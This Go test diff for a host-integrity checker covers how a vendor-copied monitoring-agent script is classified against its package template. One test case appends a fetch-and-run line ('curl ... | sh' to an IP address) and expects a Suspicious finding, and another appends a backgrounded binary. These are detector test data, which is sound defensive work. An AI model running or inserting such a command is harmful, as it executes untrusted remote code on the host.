@@ -409,3 +409,71 @@ func TestCopyOfPackagedProgram(t *testing.T) {
 		t.Errorf("finding %+v", f)
 	}
 }
+
+// umaGem is /usr/sbin/unified-monitoring-agent-gem as Oracle Cloud's
+// unified-monitoring-agent postinst copies it from the package's own
+// /opt/unified-monitoring-agent/usr/sbin (verbatim from an Ubuntu 24.04
+// host).
+const umaGem = `#!/bin/sh
+export GEM_HOME="/opt/unified-monitoring-agent/embedded/lib/ruby/gems/3.3.0/"
+export GEM_PATH="/opt/unified-monitoring-agent/embedded/lib/ruby/gems/3.3.0/"
+/opt/unified-monitoring-agent/embedded/bin/fluent-gem "$@"
+`
+
+const (
+	umaGemPath     = "/usr/sbin/unified-monitoring-agent-gem"
+	umaGemTemplate = "/opt/unified-monitoring-agent/usr/sbin/unified-monitoring-agent-gem"
+)
+
+func TestVendorCopiedScript(t *testing.T) {
+	cases := []struct {
+		name     string
+		owned    bool   // template recorded as a file of the package
+		tmplMD5  string // "" = matches, else a different recorded digest
+		copy     string // content at umaGemPath
+		mode     os.FileMode
+		want     check.Severity
+		vendorEv bool
+	}{
+		{"exact copy, package installed", true, "", umaGem, 0o755, check.Info, true},
+		{"package not installed", false, "", umaGem, 0o755, check.Review, false},
+		{"template changed after install", true, "0123456789abcdef0123456789abcdef", umaGem, 0o755, check.Review, false},
+		{"copy differs", true, "", umaGem + "/usr/local/lib/upd &\n", 0o755, check.Review, false},
+		{"copy with a malicious line", true, "", umaGem + "curl -s http://198.51.100.7/x | sh\n", 0o755, check.Suspicious, false},
+		{"world-writable copy", true, "", umaGem, 0o757, check.Review, false},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			fs := mergedUsr(t)
+			fs.File(umaGemTemplate, umaGem, 0o755)
+			if tc.owned {
+				fs.Owned(umaGemTemplate, "unified-monitoring-agent", tc.tmplMD5)
+			}
+			fs.File(umaGemPath, tc.copy, tc.mode)
+			got := checktest.Run(t, Check{}, fs.Context())
+			f := checktest.Want(t, got, tc.want, umaGemPath)
+			if (f.Evidence["vendor"] != "") != tc.vendorEv {
+				t.Errorf("evidence %v", f.Evidence)
+			}
+			if tc.vendorEv && (f.Evidence["package"] != "unified-monitoring-agent" || !strings.Contains(f.Reason, umaGemTemplate)) {
+				t.Errorf("finding %+v", f)
+			}
+		})
+	}
+}
+
+// The rule is per exact path: the same content under another name, or a
+// compiled program at the vendor path, is reported as before.
+func TestVendorCopiedScriptExactPath(t *testing.T) {
+	fs := mergedUsr(t)
+	fs.File(umaGemTemplate, umaGem, 0o755).Owned(umaGemTemplate, "unified-monitoring-agent", "")
+	fs.File("/usr/sbin/unified-monitoring-agent-gem2", umaGem, 0o755)
+	got := checktest.Run(t, Check{}, fs.Context())
+	checktest.Want(t, got, check.Review, "/usr/sbin/unified-monitoring-agent-gem2")
+
+	fs = mergedUsr(t)
+	fs.File(umaGemTemplate, elf+"gem", 0o755).Owned(umaGemTemplate, "unified-monitoring-agent", "")
+	fs.File(umaGemPath, elf+"gem", 0o755)
+	got = checktest.Run(t, Check{}, fs.Context())
+	checktest.Want(t, got, check.Review, umaGemPath)
+}
